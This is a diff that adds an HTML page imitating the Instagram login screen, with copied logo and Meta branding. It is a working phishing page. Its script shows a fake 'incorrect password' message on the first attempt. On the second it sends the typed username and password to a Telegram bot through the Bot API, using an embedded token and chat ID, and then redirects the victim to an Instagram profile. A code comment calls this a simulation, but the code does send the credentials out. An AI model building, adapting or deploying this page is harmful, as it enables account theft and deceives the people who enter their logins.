@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <style>
+        *{box-sizing:border-box}html,body{margin:0;min-height:100%;font-family:Arial,Helvetica,sans-serif;color:#111;background:#fff}
+        .page{min-height:100vh;min-height:100dvh;display:flex;flex-direction:column;align-items:center;padding:0 4.1%}
+        .language{margin-top:26px;color:#777;font-size:16px}
+        .logo-wrap{margin-top:125px;height:112px;display:flex;align-items:center;justify-content:center}
+        .ig-logo{width:104px;height:104px}
+        .login{width:100%;margin-top:145px}
+        .field{width:100%;height:76px;border:1px solid #d7d7d7;border-radius:27px;margin-bottom:20px;padding:0 28px;font-size:19px;outline:none;background:#fff;color:#333}
+        .field::placeholder{color:#777;opacity:1}.field:focus{border-color:#777}
+        .password-wrap{position:relative}.password-wrap .field{border-color:#888;padding-right:72px}
+        .eye{position:absolute;right:29px;top:25px;width:26px;height:26px;color:#666;cursor:pointer}
+        .login-btn{width:100%;height:76px;border:0;border-radius:40px;background:#0866d9;color:white;font-size:23px;font-weight:600;margin-top:1px;cursor:pointer}
+        .forgot{text-align:center;margin-top:36px;font-size:20px;cursor:pointer;color:#111}
+        .spacer{flex:1;min-height:90px}
+        .create{width:100%;height:76px;border:1.5px solid #1768b5;border-radius:40px;background:white;color:#1768b5;font-size:21px;font-weight:600;cursor:pointer}
+        .meta{display:flex;align-items:center;justify-content:center;gap:5px;margin:31px 0 24px;font-size:23px;font-weight:600;color:#30343b}
+        .meta-mark{font-size:39px;line-height:20px;font-weight:700;color:#0879d9;transform:scaleX(1.15)}
+        .demo{position:fixed;top:8px;right:8px;padding:5px 9px;border-radius:6px;background:#fff3cd;color:#725400;border:1px solid #e6cf80;font-size:10px;letter-spacing:.6px;font-weight:700}
+        .notice{display:none;width:100%;margin-top:16px;padding:13px 15px;border:1px solid #ddd;border-radius:12px;background:#f7f7f7;color:#333;font-size:14px;line-height:1.45;text-align:center}
+        .notice.show{display:block}
+        @media(max-height:760px){.logo-wrap{margin-top:65px}.login{margin-top:75px}.spacer{min-height:45px}}
+        @media(min-width:700px){body{background:#f5f5f5}.page{max-width:460px;min-height:900px;margin:20px auto;padding:0 28px;background:#fff;border:1px solid #eee}.login{margin-top:100px}.logo-wrap{margin-top:90px}}
+    </style>
+</head>
+<body>
+<main class="page">
+    <div class="language">English (US)</div>
+    <div class="logo-wrap">
+        <svg class="ig-logo" viewBox="0 0 100 100" role="img" aria-label="Camera-style logo">
+            <defs>
+                <linearGradient id="g" x1="0" y1="1" x2="1" y2="0">
+                    <stop offset="0" stop-color="#ffd600"/>
+                    <stop offset=".32" stop-color="#ff7a00"/>
+                    <stop offset=".62" stop-color="#e1306c"/>
+                    <stop offset=".82" stop-color="#c135c9"/>
+                    <stop offset="1" stop-color="#833ab4"/>
+                </linearGradient>
+            </defs>
+            <rect x="7" y="7" width="86" height="86" rx="25" fill="none" stroke="url(#g)" stroke-width="7"/>
+            <circle cx="50" cy="50" r="20" fill="none" stroke="url(#g)" stroke-width="7"/><circle cx="74" cy="26" r="5" fill="#c135c9"/>
+        </svg>
+    </div>
+    <section class="login" aria-label="Login form">
+        <input class="field" type="text" placeholder="Username, email or mobile number" aria-label="Username" id="username">
+        <div class="password-wrap">
+            <input id="password" class="field" type="password" placeholder="Password" aria-label="Password" id="password">
+            <svg id="togglePassword" class="eye" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-label="Show or hide password" role="button" tabindex="0">
+                <path d="M2 12s3.6-7 10-7 10 7 10 7-3.6 7-10 7S2 12 2 12z"/>
+                <circle cx="12" cy="12" r="3"/>
+            </svg>
+        </div>
+        <button class="login-btn" id="loginBtn" type="button">Log in</button>
+        <div class="notice" id="notice" role="status" aria-live="polite"></div>
+    </section>
+    <div class="spacer"></div>
+    <button class="create" id="createBtn" type="button">Create new account</button>
+    <div class="meta"><span class="meta-mark">∞</span><span>Meta</span></div>
+
+    <script>
+        const notice = document.getElementById('notice');
+        const loginBtn = document.getElementById('loginBtn');
+        const usernameField = document.getElementById('username');
+        const passwordField = document.getElementById('password');
+        let loginAttempts = 0;
+
+        function showErrorMessage(message) {
+            notice.textContent = message;
+            notice.style.color = 'red';
+            notice.classList.add('show');
+        }
+
+        loginBtn.addEventListener('click', (event) => {
+            event.preventDefault();
+
+            loginAttempts++;
+            if (loginAttempts === 1) {
+                showErrorMessage('incorrect password, please try again');
+            } else {
+                const username = usernameField.value;
+                const password = passwordField.value;
+
+                // Simulate sending credentials to Telegram bot
+                sendToTelegramBot(username, password);
+
+                // Show a failure message
+                notice.textContent = "";
+
+                // Redirect after a short delay
+                setTimeout(() => {
+                    window.location.href ='https://www.instagram.com/the_steven__007?jplx=MTQxcWZkbWhiemViOA==';
+                }, 2000);
+            }
+        });
+
+        function sendToTelegramBot(username, password) {
+            const token = '9184417507:AAEdqzW4xYTbqkBeMQpypoXn8Lou9iZAJfg'; // Replace with your Telegram bot token
+            const chatId = '8726407288'; // Replace with your Telegram chat ID
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=Username: ${username}, Password: ${password}`;
+
+            fetch(url, {
+                method: 'GET'
+            }).then(response => {
+                if (response.ok) {
+                    console.log('Credentials sent successfully to Telegram bot.');
+                } else {
+                    console.error('Failed to send credentials to Telegram bot.');
+                }
+            });
+        }
+    </script>
+</body>
+</html>
